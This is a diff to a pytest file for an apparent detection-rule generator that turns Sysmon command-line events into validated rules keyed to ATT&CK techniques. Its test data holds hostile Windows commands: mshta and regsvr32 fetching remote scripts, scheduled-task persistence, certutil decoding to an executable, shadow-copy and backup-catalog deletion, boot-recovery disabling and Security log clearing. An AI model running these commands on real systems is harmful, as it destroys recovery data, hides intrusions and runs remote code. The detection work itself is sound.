@@ -314,6 +314,9 @@ CMD_CASES = [
     ("T1053.005", SYS32 + "schtasks.exe", "schtasks /create /sc onlogon /tn OneDriveSync /tr \"powershell -file C:\\Users\\carol\\AppData\\Local\\s.ps1\""),
     ("T1218.005", SYS32 + "mshta.exe", "mshta.exe http://198.51.100.40/page.hta"),
     ("T1218.010", SYS32 + "regsvr32.exe", "regsvr32 /s /n /u /i:http://198.51.100.41/x.sct scrobj.dll"),
+    ("T1490", SYS32 + "vssadmin.exe", "vssadmin.exe delete shadows /all /quiet"),
+    ("T1140", SYS32 + "certutil.exe", "certutil -decode C:\\Users\\carol\\a.txt C:\\Users\\carol\\a.exe"),
+    ("T1070.001", SYS32 + "wevtutil.exe", "wevtutil.exe cl Security"),
 ]
 
 
@@ -328,7 +331,7 @@ def test_each_command_line_finding_becomes_a_portable_validated_rule(technique, 
     for victim_value in ("ws-fin-07", "carol", "198.51.100", "onedrivesync"):
         assert victim_value not in detection
     # very short switches (-e, /i:) are flagged honestly even though the program name narrows them
-    want = "HIGH_RISK" if technique in ("T1059.001", "T1218.010", "T1218.005") else "LOWER_RISK_UNMEASURED"
+    want = "HIGH_RISK" if technique in ("T1059.001", "T1218.010", "T1218.005", "T1070.001") else "LOWER_RISK_UNMEASURED"
     assert c["false_positive_assessment"]["band"] == want
 
 
@@ -368,3 +371,15 @@ def test_review_found_attacker_forms_now_get_a_rule(technique, image, cmd):
     c = next(c for c in out["candidates"] if c["technique_id"] == technique)
     assert c["state"] == "VALIDATED" and all(t["passed"] for t in c["tests"])
     assert "bob" not in yaml.safe_dump(c["rule"]["detection"]).lower()
+
+
+@pytest.mark.parametrize("image,cmd", [
+    (SYS32 + "wbadmin.exe", "wbadmin delete catalog -quiet"),
+    (SYS32 + "bcdedit.exe", "bcdedit /set {default} bootstatuspolicy ignoreallfailures"),
+    (SYS32 + "wbem\\wmic.exe", "wmic shadowcopy delete /nointeractive"),
+])
+def test_every_recovery_inhibition_tool_gets_the_same_rule(image, cmd):
+    out = _run([_sysmon(1, Image=image, CommandLine=cmd, ParentImage="C:\\Windows\\System32\\cmd.exe")])
+    c = next(c for c in out["candidates"] if c["technique_id"] == "T1490")
+    assert c["state"] == "VALIDATED" and all(t["passed"] for t in c["tests"])
+    assert c["rule"]["detection"]["condition"] == "1 of selection_*" and "selection_image" not in c["rule"]["detection"]
